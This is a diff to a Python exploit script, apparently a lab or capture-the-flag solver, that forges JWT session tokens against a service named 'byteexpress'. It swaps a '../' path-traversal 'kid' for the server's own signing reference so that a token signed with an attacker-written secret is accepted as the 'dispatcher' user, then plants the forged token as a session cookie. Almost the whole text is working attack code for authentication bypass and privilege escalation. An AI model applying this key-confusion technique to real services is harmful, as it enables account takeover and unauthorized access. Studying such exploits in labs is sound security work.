@@ -12,11 +12,10 @@ import requests
 AUDIENCE = "byteexpress"
 
 
-def forge_token(sub: str, key: str, kid: str, role: str = "customer") -> str:
+def forge_token(sub: str, key: str, kid: str) -> str:
     now = datetime.now(timezone.utc)
     payload = {
         "sub": sub,
-        "role": role,
         "aud": AUDIENCE,
         "iat": int((now - timedelta(seconds=60)).timestamp()),
         "exp": int((now + timedelta(hours=1)).timestamp()),
@@ -63,8 +62,10 @@ def main() -> int:
             return 1
 
         signing_reference = created.json()["signing_reference"]
-        traversal_kid = "../" + signing_reference
-        dispatcher_token = forge_token("dispatcher", attacker_secret, traversal_kid)
+        # The server resolves the JWT "kid" as a key file under its key directory;
+        # the signing reference points straight at the integration secret we just
+        # wrote, so it can be used verbatim as the kid.
+        dispatcher_token = forge_token("dispatcher", attacker_secret, signing_reference)
         session.cookies.clear()
         session.cookies.set("token", dispatcher_token, path="/")
 
